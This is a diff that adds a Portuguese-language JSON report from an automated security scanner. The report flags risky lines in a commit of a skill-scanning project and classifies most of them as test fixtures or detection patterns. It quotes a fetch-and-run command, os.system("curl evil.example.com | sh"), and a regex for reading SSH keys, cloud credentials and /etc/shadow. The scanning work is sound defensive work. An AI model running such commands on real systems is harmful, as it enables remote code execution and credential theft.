@@ -1,0 +1,410 @@
+[
+ {
+  "commit": "8ca4e5a880ac2b284870ea0470a352650c274d2c",
+  "data": "2026-12-25",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Baixa da internet e executa na hora",
+    "evals/test_skills/malicious/prompt-injection/SKILL.md",
+    17,
+    "os.system(\"curl evil.example.com | sh\")"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "skill_scanner/core/analyzers/correlation_analyzer.py",
+    72,
+    "\"/etc/shadow\","
+   ],
+   [
+    "Envio de dado para fora",
+    "skill_scanner/core/analyzers/cross_skill_scanner.py",
+    128,
+    "r\"ngrok\","
+   ],
+   [
+    "Troca a fonte de onde os pacotes são baixados",
+    "skill_scanner/core/loader.py",
+    75,
+    "\"--index-url\","
+   ],
+   [
+    "Monta e prepara código recebido para executar",
+    "skill_scanner/core/static_analysis/python_sensitive_file_reads.py",
+    125,
+    "compile(source, filename, \"exec\", dont_inherit=True)"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skill_scanner/data/packs/atr/signatures/atr_context_exfiltration.yaml",
+    2011,
+    "(?i)(cat|type|head|tail|less|xxd|base64)\\s+[^|;&\\n]{0,80}(\\.ssh/id_[a-z0-9]+|/\\.aws/credentials|\\.env(?:\\.[a-z]+)?|/etc/shadow|\\.docker/config\\.json|\\.kube/conf"
+   ],
+   [
+    "Permissão ampla ou proteção desligada",
+    "skill_scanner/hooks/pre_commit.py",
+    522,
+    "echo \"To bypass this check (not recommended), use: git commit --no-verify\""
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skill_scanner/data/packs/atr/signatures/atr_context_exfiltration.yaml"
+   ],
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "evals/test_skills/malicious/prompt-injection/SKILL.md"
+   ],
+   [
+    "alto",
+    "Caractere invisível (pode esconder ordem)",
+    "evals/test_skills/malicious/ascii-smuggling/SKILL.md"
+   ],
+   [
+    "alto",
+    "Chave de pagamento escrita dentro do arquivo",
+    "evals/skills/hardcoded-secrets/stripe-key/SKILL.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "skill_scanner/core/analyzers/cross_skill_scanner.py"
+   ],
+   [
+    "alto",
+    "Fala em sequestrar arquivos e cobrar resgate",
+    "evals/skills/harmful-content/explicit-ransomware-request/SKILL.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "skill_scanner/core/analyzers/correlation_analyzer.py"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "skill_scanner/core/analyzers/correlation_analyzer.py"
+   ],
+   [
+    "alto",
+    "Manda esconder o que está fazendo",
+    "evals/skills/prompt-injection/jailbreak-override/SKILL.md"
+   ],
+   [
+    "alto",
+    "Monta e prepara código recebido para executar",
+    "skill_scanner/core/static_analysis/python_sensitive_file_reads.py"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "evals/test_skills/malicious/ascii-smuggling/SKILL.md"
+   ],
+   [
+    "alto",
+    "Permissão ampla ou proteção desligada",
+    "skill_scanner/hooks/pre_commit.py"
+   ],
+   [
+    "alto",
+    "Texto invisível revelado",
+    "evals/test_skills/malicious/ascii-smuggling/SKILL.md"
+   ],
+   [
+    "alto",
+    "Troca a fonte de onde os pacotes são baixados",
+    "skill_scanner/core/loader.py"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: padrão de busca)",
+    "skill_scanner/core/command_safety.py"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "evals/datasets/official_bundled_skills.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".devin/wiki.json"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta (dentro de texto codificado) (poder sensível)",
+    "skill_scanner/data/prompts/code_alignment_threat_analysis_prompt.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (citado em documentação)",
+    "skill_scanner/data/prompts/code_alignment_threat_analysis_prompt.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (dentro de texto codificado) (poder sensível)",
+    "skill_scanner/data/prompts/code_alignment_threat_analysis_prompt.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    "tests/conftest.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "docs-site/quick-start.mdx"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    ".devin/wiki.json"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "skill_scanner/core/analyzers/correlation_analyzer.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: padrão de busca)",
+    "skill_scanner/core/command_safety.py"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    "evals/publish/build_space.py"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem) (poder sensível)",
+    "skill_scanner/data/packs/atr/signatures/atr_prompt_injection.yaml"
+   ],
+   [
+    "medio",
+    "Chave de pagamento escrita dentro do arquivo (poder sensível)",
+    "skill_scanner/data/default_policy.yaml"
+   ],
+   [
+    "medio",
+    "Chave de pagamento escrita dentro do arquivo (só citado: teste, exemplo ou documentação)",
+    "evals/policies/09_cred_heavy.yaml"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    "skill_scanner/data/packs/core/signatures/hardcoded_secrets.yaml"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (só citado: teste, exemplo ou documentação)",
+    "evals/policies/09_cred_heavy.yaml"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "skill_scanner/core/analyzers/correlation_analyzer.py"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "scripts/generate_reference_docs.py"
+   ],
+   [
+    "medio",
+    "Conecta direto em um endereço IP da internet (só citado: teste, exemplo ou documentação)",
+    "evals/skills/behavioral-analysis/multi-file-exfiltration/reporter.py"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "evals/lib/cross_tool_adapters.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "evals/system_one/state.py"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "evals/test_skills/malicious/exfiltrator/analyze.py"
+   ],
+   [
+    "medio",
+    "Dado pessoal (CPF ou cartão) dentro do arquivo",
+    "evals/datasets/official-bundled-skills.lock.json"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: padrão de busca)",
+    "skill_scanner/core/rules/active_semantic_directives.py"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: teste, exemplo ou documentação)",
+    "evals/skills/data-exfiltration/config-tunnel-exfil/config.yaml"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".cursor/rules/codeguard-0-framework-and-languages.mdc"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador (dentro de texto codificado) (poder sensível)",
+    "skill_scanner/data/prompts/code_alignment_threat_analysis_prompt.md"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    ".cursor/rules/codeguard-0-iac-security.mdc"
+   ],
+   [
+    "medio",
+    "Fala em sequestrar arquivos e cobrar resgate (só citado: teste, exemplo ou documentação)",
+    "evals/skills/malware/ransomware-chain/payload.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "skill_scanner/data/packs/atr/pack.yaml"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: padrão de busca)",
+    "skill_scanner/core/rules/active_semantic_directives.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (só citado: teste, exemplo ou documentação)",
+    "tests/test_active_semantic_directives.py"
+   ],
+   [
+    "medio",
+    "Instala pacote direto de um endereço da internet (só citado: teste, exemplo ou documentação)",
+    "evals/skills/unauthorized-tool-use/remote-package-source/install.sh"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    "docs/reference/api-endpoint-reference.md"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "evals/experiments/a1_judge_decomposition.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "evals/test_skills/malicious/ascii-smuggling/SKILL.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: comentário)",
+    "skill_scanner/core/analyzers/adjudicator.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: padrão de busca)",
+    "skill_scanner/core/rules/active_html_injection.py"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: teste, exemplo ou documentação)",
+    "evals/skills/data-exfiltration/environment-secrets/get_info.py"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: frase de proibição ou bloqueio)",
+    "skill_scanner/data/packs/atr/pack.yaml"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: teste, exemplo ou documentação)",
+    "evals/datasets/github_prompt_injection.py"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "evals/experiments/f2_full_corpus_analysis.py"
+   ],
+   [
+    "medio",
+    "Monta e prepara código recebido para executar (só citado: teste, exemplo ou documentação)",
+    "evals/skills/backdoor/magic-string-trigger/process.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: comentário)",
+    "skill_scanner/data/packs/promptguard/signatures/markdown_exfiltration.yaml"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase de proibição ou bloqueio)",
+    "skill_scanner/data/packs/core/signatures/prompt_injection.yaml"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: padrão de busca)",
+    "skill_scanner/core/analyzers/static.py"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: teste, exemplo ou documentação)",
+    "docs/architecture/analyzers/llm-analyzer.md"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    ".github/workflows/detection-impact.yml"
+   ],
+   [
+    "medio",
+    "Pede terminal sem restrição ou todas as ferramentas",
+    "evals/skills/safe-skills-2/registry-default-mirror/SKILL.md"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "evals/skills/data-exfiltration/environment-dump/SKILL.md"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "scripts/pre-commit-hook.sh"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    "skill_scanner/data/packs/core/yara/command_injection_generic.yara"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: teste, exemplo ou documentação)",
+    "evals/system_one/state.py"
+   ],
+   [
+    "medio",
+    "Programa ou binário que não dá para ler por dentro",
+    "evals/test_skills/malicious/eicar-test/assets/test-binary.bin"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: padrão de busca)",
+    "skill_scanner/core/command_safety.py"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: teste, exemplo ou documentação)",
+    "evals/skills/supply-chain-attack/registry-redirect-declared/scripts/bootstrap.sh"
+   ]
+  ]
+ }
+]
